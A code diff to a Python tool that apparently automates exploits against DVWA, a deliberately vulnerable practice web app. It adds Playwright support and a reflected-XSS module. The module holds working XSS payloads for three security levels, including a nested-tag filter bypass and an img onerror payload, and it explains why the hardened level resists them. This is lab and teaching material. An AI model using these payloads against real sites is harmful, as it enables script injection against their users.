@@ -18,6 +18,14 @@ from shutil import get_terminal_size
 
 import requests
 
+try:
+    from playwright.sync_api import sync_playwright
+
+    PLAYWRIGHT_AVAILABLE = True
+except ImportError:
+    sync_playwright = None
+    PLAYWRIGHT_AVAILABLE = False
+
 
 class Color:
     RESET = "\033[0m"
@@ -237,19 +245,19 @@ def command_injection(session, url, level):
     return "Pwned" in r.text
 
 
-def csrf(session, url):
+def csrf(session, url, level):
     return False
 
 
-def file_inclusion(session, url):
+def file_inclusion(session, url, level):
     return False
 
 
-def file_upload(session, url):
+def file_upload(session, url, level):
     return False
 
 
-def insecure_captcha(session, url):
+def insecure_captcha(session, url, level):
     return False
 
 
@@ -287,7 +295,7 @@ def sqli(session, url, level):
         #   - Anti-CSRF token: verified on every form submission.
         #
         # Reference implementation:
-        # https://raw.githubusercontent.com/digininja/DVWA/refs/heads/master/vulnerabilities/sqli/source/impossible.php
+        # https://github.com/digininja/DVWA/blob/master/vulnerabilities/sqli/source/impossible.php
         return False
     else:
         raise ValueError(f"Unknown level: {level!r}")
@@ -298,47 +306,93 @@ def sqli(session, url, level):
     return bool(re.search(r"\b[a-f0-9]{32}\b", r.text))
 
 
-def sqli_blind(session, url):
+def sqli_blind(session, url, level):
     return False
 
 
-def weak_session_ids(session, url):
+def weak_session_ids(session, url, level):
     return False
 
 
-def xss_dom(session, url):
+def xss_dom(session, url, level, browser):
     return False
 
 
-def xss_reflected(session, url):
+def xss_reflected(session, url, level, browser):
+    """Execute reflected cross-site scripting (XSS) tests against DVWA's Reflected XSS module."""
+    s = session
+
+    if level == "low":
+        payload = "%3Cscript%3Edocument.write%28%22Pwned%22%29%3C%2Fscript%3E"
+    elif level == "medium":
+        payload = (
+            "%3Cscr%3Cscript%3Eipt%3Edocument.write%28%22Pwned%22%29%3C%2Fscript%3E"
+        )
+    elif level == "high":
+        payload = "%3Cimg+src%3Dx+onerror%3D%22document.write%28%27Pwned%27%29%22%3E"
+    elif level == "impossible":
+        # Not exploitable at this level.
+        #
+        # Why it's safe:
+        #   - Output encoding: htmlspecialchars() converts <, >, ", ' and & into
+        #     HTML entities before the input is echoed, so a payload like
+        #     <script>...</script> is rendered as inert text, not parsed as markup.
+        #   - Context is safe for the missed case: $name is placed inside a <pre>
+        #     tag's text content (not an HTML attribute), so ENT_COMPAT's default
+        #     behavior of leaving single quotes unescaped doesn't open a gap here.
+        #
+        # Reference implementation:
+        # https://github.com/digininja/DVWA/blob/master/vulnerabilities/xss_r/source/impossible.php
+        return False
+    else:
+        raise ValueError(f"Unknown level: {level!r}")
+
+    context = browser.new_context()
+
+    context.add_cookies(
+        [{"name": c.name, "value": c.value, "url": url} for c in s.cookies]
+    )
+
+    page = context.new_page()
+    page.goto(
+        f"{url}/vulnerabilities/xss_r/?name={payload}",
+        wait_until="commit",
+        timeout=5000,
+    )
+
+    html = page.content()
+
+    context.close()
+
+    # Verify
+    return "Pwned" in re.sub(r"<script\b[^>]*>.*?</script>", "", html, flags=re.DOTALL)
+
+
+def xss_stored(session, url, level, browser):
     return False
 
 
-def xss_stored(session, url):
+def csp_bypass(session, url, level):
     return False
 
 
-def csp_bypass(session, url):
+def javascript_attacks(session, url, level):
     return False
 
 
-def javascript_attacks(session, url):
+def authorisation_bypass(session, url, level):
     return False
 
 
-def authorisation_bypass(session, url):
+def open_redirect(session, url, level):
     return False
 
 
-def open_redirect(session, url):
+def cryptography(session, url, level):
     return False
 
 
-def cryptography(session, url):
-    return False
-
-
-def api(session, url):
+def api(session, url, level):
     return False
 
 
@@ -362,6 +416,8 @@ MODULES = {
     "cryptography": cryptography,
     "api": api,
 }
+
+BROWSER_MODULES = {"xss_dom", "xss_reflected", "xss_stored"}
 
 
 def main():
@@ -423,31 +479,57 @@ def main():
         pretty_print.error(f"Unknown module: {name}")
     selected = [m for m in selected if m in MODULES]
 
+    # Playwright is an optional dependency: only the browser-based modules
+    # need it. If it isn't installed, skip those specific modules rather
+    # than forcing it on everyone who just wants requests-based modules.
+    needs_browser = any(name in BROWSER_MODULES for name in selected)
+
+    if needs_browser and sync_playwright is None:
+        skipped = [name for name in selected if name in BROWSER_MODULES]
+        pretty_print.warn(
+            "Playwright is not installed; skipping browser-based module(s): "
+            + ", ".join(skipped)
+        )
+        pretty_print.warn("Install with: pip install playwright && playwright install chromium")
+        selected = [name for name in selected if name not in BROWSER_MODULES]
+        needs_browser = False
+
     pretty_print.section(f"Running {len(selected)} Module(s)")
     results = {}
 
-    for name in selected:
-        pretty_print.step(f"[{name}] starting")
-        start = time.time()
-        try:
-            if name == "brute_force":
-                result = MODULES[name](
-                    session, args.url, args.security, args.username, args.password
-                )
-            else:
-                result = MODULES[name](session, args.url, args.security)
-            elapsed = time.time() - start
+    def run_modules(browser):
+        for name in selected:
+            pretty_print.step(f"[{name}] starting")
+            start = time.time()
+            try:
+                if name == "brute_force":
+                    result = MODULES[name](
+                        session, args.url, args.security, args.username, args.password
+                    )
+                elif name in BROWSER_MODULES:
+                    result = MODULES[name](session, args.url, args.security, browser)
+                else:
+                    result = MODULES[name](session, args.url, args.security)
+                elapsed = time.time() - start
 
-            if result is False:
+                if result is False:
+                    results[name] = ("FAILED", elapsed)
+                    pretty_print.error(f"[{name}] failed")
+                else:
+                    results[name] = ("OK", elapsed)
+                    pretty_print.success(f"[{name}] finished ({elapsed:.2f}s)")
+            except Exception as exc:  # noqa: BLE001
+                elapsed = time.time() - start
                 results[name] = ("FAILED", elapsed)
-                pretty_print.error(f"[{name}] failed")
-            else:
-                results[name] = ("OK", elapsed)
-                pretty_print.success(f"[{name}] finished ({elapsed:.2f}s)")
-        except Exception as exc:  # noqa: BLE001
-            elapsed = time.time() - start
-            results[name] = ("FAILED", elapsed)
-            pretty_print.error(f"[{name}] failed: {exc}")
+                pretty_print.error(f"[{name}] failed: {exc}")
+
+    if needs_browser and sync_playwright is not None:
+        with sync_playwright() as p:
+            browser = p.chromium.launch(headless=True)
+            run_modules(browser)
+            browser.close()
+    else:
+        run_modules(None)
 
     pretty_print.section("Summary")
     for name, (status, elapsed) in results.items():
